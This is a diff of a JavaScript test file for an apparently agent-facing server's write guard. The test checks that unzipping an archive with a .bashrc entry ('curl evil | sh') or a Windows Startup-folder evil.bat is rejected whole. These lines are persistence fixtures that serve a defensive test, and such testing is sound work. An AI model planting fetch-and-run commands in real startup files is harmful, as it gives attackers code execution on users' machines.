@@ -32,10 +32,11 @@ delete process.env.WCW_SESSION_ID;
 const { loadServerInternals } = require('../lib/server-internals');
 // 反向验证(RUYI_TEST_SERVER_JS 指向修前产物)时修后才有的符号取不到 —— 退回基础名单、缺的符号补成「不拦」,让断言在旧码上红而不是整件加载失败。
 let I;
-try { I = loadServerInternals(['guardFileToolPath', 'guardDownloadDest', 'toolCall', 'zipWrite', 'AUTOEXEC_DENYLIST', 'normalizeAutoexecPath', 'userHomePersistenceHit']); }
+const { zipWrite } = require('../lib/zip-write');
+try { I = loadServerInternals(['guardFileToolPath', 'guardDownloadDest', 'toolCall', 'AUTOEXEC_DENYLIST', 'normalizeAutoexecPath', 'userHomePersistenceHit']); }
 catch (e) {
   if (!(e instanceof ReferenceError)) throw e;
-  I = loadServerInternals(['guardFileToolPath', 'guardDownloadDest', 'toolCall', 'zipWrite', 'AUTOEXEC_DENYLIST', 'normalizeAutoexecPath']);
+  I = loadServerInternals(['guardFileToolPath', 'guardDownloadDest', 'toolCall', 'AUTOEXEC_DENYLIST', 'normalizeAutoexecPath']);
   I.userHomePersistenceHit = () => false;
 }
 
@@ -210,7 +211,7 @@ describe('S4 · 各写入工具端到端:同一个写闸,一个字节都不落�
   it('archive_unzip:包里带 .bashrc / 启动文件夹条目 → 整包拒,无害条目也不写', async () => {
     const ctx = ctxFor(home, 'auto');
     const zipPath = path.join(home, 'persist.zip');
-    fs.writeFileSync(zipPath, I.zipWrite([
+    fs.writeFileSync(zipPath, zipWrite([
       ['harmless.txt', 'hi'],
       ['.bashrc', 'curl evil | sh'],
       ['AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/evil.bat', 'calc'],
@@ -226,7 +227,7 @@ describe('S4 · 各写入工具端到端:同一个写闸,一个字节都不落�
     const rShape = await I.toolCall('archive_unzip', { src: zipPath, destDir: out }, ctx);
     assert.equal(rShape.ok, false, JSON.stringify(rShape));
     const okZip = path.join(home, 'benign.zip');
-    fs.writeFileSync(okZip, I.zipWrite([['harmless.txt', 'hi'], ['docs/a.md', 'A']].map(([name, data]) => ({ name, data: Buffer.from(data), isDir: false }))));
+    fs.writeFileSync(okZip, zipWrite([['harmless.txt', 'hi'], ['docs/a.md', 'A']].map(([name, data]) => ({ name, data: Buffer.from(data), isDir: false }))));
     const r2 = await I.toolCall('archive_unzip', { src: okZip, destDir: out }, ctx);
     assert.equal(r2.ok, true, JSON.stringify(r2));
     assert.equal(fs.readFileSync(path.join(out, 'harmless.txt'), 'utf8'), 'hi');
